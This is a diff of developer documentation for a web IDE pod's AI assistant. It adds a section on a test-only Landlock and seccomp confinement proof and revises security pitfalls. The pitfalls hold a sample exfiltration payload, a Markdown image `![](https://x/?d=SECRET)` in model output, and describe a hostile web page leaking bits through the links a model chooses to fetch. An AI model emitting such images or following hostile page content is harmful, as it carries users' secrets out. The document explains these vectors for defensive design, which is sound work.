@@ -151,6 +151,22 @@ make e2e            # browser tests, all suites, in parallel workers
 - Code navigation needs the language servers in the pod's `PATH` (`gopls` also needs `go`). The unit keeps the `PATH` of the shell that installed it.
 - Versions: `make build` stamps the binary with `git describe` (`web-ide-pod -version`, shown on the home page). Pushing a tag `v*` runs `.github/workflows/release.yml`, which builds the Linux and macOS archives and publishes the release with the notes of that version in `CHANGELOG.md`; `scripts/install.sh v1.2.3` installs one as the service.
 
+### Linux confinement proof
+
+The #255 proof runs only in Go tests. Run it on Linux amd64 with Landlock ABI 6 or later. The command builds a static test binary and uses it as the only executable in the proof.
+
+```sh
+CGO_ENABLED=0 go test -tags confine_proof ./pod/plugins/confine -run 'Test(LinuxConfinementProof|ProofSupport)$' -count=1 -v
+```
+
+The launcher applies the existing Landlock rule builder to a disposable synthetic repository snapshot, a fake home, a private scratch with a cache, and the copied binary. The task gets read-only access to the snapshot and fake home. The launcher replaces the environment and closes inherited descriptors above standard I/O on re-exec. The proof's seccomp allowlist blocks socket creation and changes to file permissions. It permits Go runtime threads. The proof runs in one process and blocks further exec before the task.
+
+A supported Landlock ABI permits the setup attempt. The re-executed process verifies the pipes, the removal of an inherited descriptor, and the denial of socket creation, snapshot writes, and access to synthetic credentials, shared Git metadata and a sibling repository. Only then does it read the fixture, run its fixed assertion and write the results in scratch. The tests cover refusal for an unavailable ABI and an ambiguous denial. The deadline case verifies that the parent kills and reaps a stalled process and that test cleanup removes its fixture.
+
+The #255 development run passed these checks on Linux amd64 with Landlock ABI 8 and Go 1.27.
+
+The proof uses fixed Go code and synthetic inputs. It covers the actual re-exec path for that binary. Shells, additional toolchains, multiple processes, real worktrees and SSH are outside its scope. The test owns its temporary files and assumes the parent test process and same-user file staging are trusted. Before enabling the #370 pilot, verify the selected profile and its descendants at launch. Review #367 Shadow results and apply the authorization checks in #370.
+
 ## Pitfalls
 
 The pitfalls of one area are in its README: [pod](../../pod/packages.md) (git, tunnel, identity, settings sync, LAN, multi-pod, power, relay pages), [web/src](../../web/src/README.md) (editor, Solid, DOM, clipboard, mouse), [e2e](../../e2e/README.md). The ones that span areas stay here.
@@ -159,7 +175,7 @@ The pitfalls of one area are in its README: [pod](../../pod/packages.md) (git, t
 
 - **Web content and SSRF**: `web_fetch` dials through `webClient` only: its `net.Dialer.Control` refuses loopback, private, link-local, CGNAT, multicast and reserved addresses, the IPv4 ones in IPv6 forms and the addresses of the machine, on the resolved IP of each connection (DNS rebinding and redirects included), and ignores the proxy of the environment. Never fetch a URL of the model with another client. `WEBIDE_WEB_ALLOW` (host:port) lifts it for the e2e tests only.
 - **Remote images**: the pod page has no CSP. A Markdown image of a model (`![](https://x/?d=SECRET)`) would load at once and carry data out. The AI plugin renders the texts of the models with `remoteImages: false` (`Markdown` of `plugins/ai/web/plugin.ts`, `renderMarkdown` in `web/src/ui/markdown.ts`): a remote image becomes a link. Keep it for any new view of a model's text.
-- **Covert channel left**: the links of a fetched page may be fetched. A hostile page that lists many links can learn a few bits from the ones the model picks. The taint, and #255 (commands confined, no network), are the barrier, not the provenance.
+- **Covert channel left**: the links of a fetched page may be fetched. A hostile page that lists many links can learn a few bits from the ones the model picks. The Assistant applies its taint and approval rules to commands. #255 provides a separate [test-only confinement proof](#linux-confinement-proof).
 
 ## Known limitations
 
